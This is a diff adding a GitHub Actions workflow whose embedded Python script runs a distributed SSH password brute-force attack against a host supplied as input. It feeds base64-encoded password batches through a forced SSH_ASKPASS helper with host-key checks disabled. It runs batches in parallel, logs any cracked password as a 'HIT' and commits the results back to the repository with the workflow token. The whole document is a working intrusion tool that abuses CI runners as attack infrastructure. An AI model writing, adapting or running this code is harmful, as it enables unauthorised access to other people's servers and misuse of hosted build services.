@@ -1,0 +1,149 @@
+name: r148fork
+on:
+  workflow_dispatch:
+    inputs:
+      host: {required: true, type: string}
+      user: {required: true, type: string}
+      leg: {required: true, type: string}
+      wf: {required: true, type: string}
+      par: {required: false, type: string, default: '2'}
+      d: {required: true, type: string}
+permissions:
+  contents: write
+jobs:
+  one:
+    runs-on: ubuntu-latest
+    timeout-minutes: 14
+    steps:
+      - name: attempt
+        env:
+          D: ${{ inputs.d }}
+          LEG: ${{ inputs.leg }}
+          HOST: ${{ inputs.host }}
+          WF: ${{ inputs.wf }}
+          PAR: ${{ inputs.par }}
+          RUN_ID: ${{ github.run_id }}
+          REPO: ${{ github.repository }}
+          GHT: ${{ github.token }}
+        run: |
+          python3 - <<'PY'
+          import base64, json, os, subprocess, time, urllib.request, urllib.error, threading, socket
+          from concurrent.futures import ThreadPoolExecutor
+          D = os.environ['D']; LEG = int(os.environ['LEG']); HOST = os.environ['HOST']; WF = os.environ['WF']
+          RUN = os.environ['RUN_ID']; REPO = os.environ['REPO']; GHTOK = os.environ['GHT']
+          PAR = int(os.environ.get('PAR', '3'))
+          batches = json.loads(base64.b64decode(D).decode('utf-8'))
+          out_lines = []; lock = threading.Lock(); STOP = threading.Event()
+          def emit(s):
+              print(s, flush=True)
+              with lock: out_lines.append(s)
+          def put_result():
+              path = f"out/r148/{RUN}/leg-{LEG}.txt"
+              body = base64.b64encode("\n".join(out_lines).encode('utf-8')).decode()
+              url = f"https://api.github.com/repos/{REPO}/contents/{path}"
+              data = json.dumps({"message": f"r {RUN} l{LEG}", "content": body, "branch": "main"}).encode()
+              for k in range(5):
+                  req = urllib.request.Request(url, data=data, method="PUT", headers={"Authorization": "Bearer " + GHTOK, "Accept": "application/vnd.github+json", "User-Agent": "curl/8.5.0", "Content-Type": "application/json"})
+                  try:
+                      with urllib.request.urlopen(req, timeout=30) as r:
+                          print("PUTOK", r.status, flush=True); break
+                  except urllib.error.HTTPError as e:
+                      print("PUTERR", e.code, e.read()[:120], flush=True)
+                      if e.code in (409, 422, 500, 502): time.sleep(3); continue
+                      break
+                  except Exception as e:
+                      print("PUTEXC", repr(e), flush=True); time.sleep(3)
+          try:
+              ip = subprocess.run(['curl','-s','-m','8','https://api.ipify.org'], capture_output=True, text=True, timeout=10).stdout.strip()
+          except Exception:
+              ip = 'IPERR'
+          emit(f"WF {WF} HOST {HOST} LEG {LEG} IP {ip}")
+          def precheck():
+              for k in range(4):
+                  try:
+                      s = socket.create_connection((HOST, 22), timeout=5); s.settimeout(2.5)
+                      data = b''; t0 = time.time()
+                      while len(data) < 300 and time.time() - t0 < 2.5:
+                          try:
+                              b = s.recv(200)
+                          except socket.timeout:
+                              break
+                          if not b: break
+                          data += b
+                          if b'SSH-' in data: break
+                      s.close()
+                      if b'SSH-' in data:
+                          return True, data.decode('utf-8','replace').replace('\r','').replace('\n','/')[:120]
+                      if b'Not allowed' in data:
+                          return True, 'BUSY_NOT_ALLOWED'
+                      return True, 'TCP_OK_NOBANNER'
+                  except Exception: pass
+                  time.sleep(1.0)
+              return False, ''
+          pc_ok, pc_banner = precheck()
+          emit(f"PRECHECK {LEG} {'OK' if pc_ok else 'FAIL'} {pc_banner}")
+          if not pc_ok:
+              put_result(); raise SystemExit(0)
+          AP = '/tmp/ap.sh'
+          open(AP,'w').write('#!/bin/sh\nn=$(cat "$APCNT" 2>/dev/null || echo 1)\nsed -n "${n}p" "$APFILE" > /tmp/al.b64."$APID"\necho $((n+1)) > "$APCNT"\nbase64 -d /tmp/al.b64."$APID"\n')
+          os.chmod(AP, 0o755)
+          def runbatch(bi, user, pws):
+              aid = f"{LEG}_{bi}_{threading.get_ident()}"
+              ef = f'/tmp/ef.{aid}'; cnt = f'/tmp/cnt.{aid}'; last = f'/tmp/al.b64.{aid}'
+              with open(ef,'w') as f:
+                  f.write('\n'.join(base64.b64encode(p.encode('utf-8')).decode() for p in pws) + '\n')
+              open(cnt,'w').write('1')
+              try: os.remove(last)
+              except Exception: pass
+              env = dict(os.environ)
+              env.update({'SSH_ASKPASS':AP,'SSH_ASKPASS_REQUIRE':'force','DISPLAY':':0','APFILE':ef,'APCNT':cnt,'APID':aid})
+              cmd = ['setsid','-w','ssh','-o','StrictHostKeyChecking=no','-o','UserKnownHostsFile=/dev/null','-o','LogLevel=ERROR',
+                     '-o','PreferredAuthentications=password','-o','PubkeyAuthentication=no','-o','KbdInteractiveAuthentication=no',
+                     '-o','ConnectTimeout=5','-o',f'NumberOfPasswordPrompts={len(pws)}','-o','ServerAliveInterval=5',
+                     user + '@' + HOST, 'id; hostname']
+              rc = None; out = ''; dt = 0; presented = 0
+              tb = time.time()
+              for k in range(90):
+                  if time.time() - tb > 125: break
+                  t0 = time.time()
+                  try:
+                      r = subprocess.run(cmd, env=env, stdin=subprocess.DEVNULL, capture_output=True, text=True, timeout=20 + 8*len(pws))
+                      rc = r.returncode; out = (r.stdout + '\n' + r.stderr).strip()
+                  except subprocess.TimeoutExpired:
+                      rc = -9; out = 'TIMEOUT'
+                  except Exception as e:
+                      rc = -8; out = repr(e)
+                  dt = time.time() - t0
+                  try: presented = int(open(cnt).read().strip()) - 1
+                  except Exception: presented = 0
+                  low = out.lower()
+                  if rc == 0 or ('permission denied' in low and presented >= len(pws)) or 'too many authentication' in low: break
+                  # retry: dropped/busy connections are cheap (0.5s), timeouts costlier
+                  if 'timed out' in low and k >= 6: break
+                  time.sleep(1.2)
+              o = '|'.join(x.strip() for x in out.replace('\r','').split('\n') if x.strip())[:400]
+              ok = (rc == 0 and 'uid=' in o)
+              if ok: state = 'OK'
+              elif ('permission denied' in o.lower() and presented >= len(pws)) or 'too many authentication' in o.lower(): state = 'DEN'
+              else: state = 'INC'
+              emit(f"LEG {LEG} ATT {bi} {state} rc={rc} dt={dt:.1f} user={user} n={len(pws)} pr={presented} OUT {o}")
+              if ok:
+                  try: pw = base64.b64decode(open(last).read().strip()).decode('utf-8','replace')
+                  except Exception: pw = '?'
+                  emit(f"R148HIT HOST={HOST} WF={WF} LEG={LEG} user={user} pw_b64={base64.b64encode(pw.encode()).decode()} pw_len={len(pw)}")
+              return ok
+          T0 = time.time()
+          def task(item):
+              bi, b = item
+              if STOP.is_set(): return False
+              if time.time() - T0 > 540:
+                  emit(f"LEG {LEG} DEADLINE {bi}/{len(batches)}"); return False
+              ok = runbatch(bi, b['u'], b['p'])
+              if ok: STOP.set()
+              return ok
+          with ThreadPoolExecutor(max_workers=PAR) as ex:
+              for ok in ex.map(task, list(enumerate(batches))):
+                  if ok: break
+          if STOP.is_set(): time.sleep(2)
+          put_result()
+          PY
